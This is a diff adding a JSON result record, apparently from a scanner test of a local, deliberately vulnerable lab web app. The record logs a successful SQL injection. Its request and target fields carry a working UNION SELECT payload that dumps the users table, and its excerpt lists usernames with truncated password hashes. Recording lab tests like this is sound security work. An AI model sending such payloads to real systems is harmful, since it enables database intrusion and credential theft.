@@ -1,0 +1,14 @@
+{
+  "timestamp_utc": "2026-12-11T15:02:44Z",
+  "module": "sqli",
+  "test": "union_dump",
+  "target": "http://127.0.0.1:4280/vulnerabilities/sqli/?id=1%27+UNION+SELECT+user%2C+password+FROM+users+--+&Submit=Submit",
+  "owasp": "A03:2021",
+  "cwe": "CWE-89",
+  "attack": "T1190",
+  "vulnerable": true,
+  "request": "GET http://127.0.0.1:4280/vulnerabilities/sqli/?id=1%27+UNION+SELECT+user%2C+password+FROM+users+--+&Submit=Submit",
+  "response_excerpt": "[volcado UNION redactado] admin admin…, admin 5f4dcc…, gordonb e99a18…, 1337 8d3533…, pablo 0d107d…, smithy 5f4dcc…",
+  "response_sha256": "922998a94813b57b034bfe4f5e754a695f66bbf51f9dd86bc77cb85bc57122b2",
+  "notes": "cuentas_recuperadas=6; volcado_redactado=[admin admin…, admin 5f4dcc…, gordonb e99a18…, 1337 8d3533…, pablo 0d107d…, smithy 5f4dcc…]"
+}
